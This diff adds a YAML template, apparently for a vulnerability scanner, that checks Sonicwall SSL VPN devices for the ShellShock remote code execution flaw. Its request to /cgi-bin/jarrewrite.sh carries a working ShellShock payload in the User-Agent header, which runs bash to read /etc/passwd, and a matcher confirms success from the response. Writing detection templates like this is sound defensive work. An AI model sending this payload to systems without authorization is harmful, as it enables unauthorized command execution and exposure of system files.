@@ -1,0 +1,34 @@
+id: sonicwall-sslvpn-shellshock
+info:
+  name: Sonicwall SSLVPN - Remote Code Execution (ShellShock)
+  severity: critical
+  tags:
+  - shellshock
+  - sonicwall
+  - rce
+  - vpn
+  - vuln
+requests:
+- raw:
+  - 'GET /cgi-bin/jarrewrite.sh HTTP/1.1
+
+    Host: {{Hostname}}
+
+    User-Agent: "() { :; }; echo ; /bin/bash -c ''cat /etc/passwd''"
+
+    Accept: */*
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    condition: or
+    regex:
+    - 'root:.*:0:0:'
+  - type: status
+    status:
+    - 200
+fingerprint:
+  technologies:
+  - sonicwall
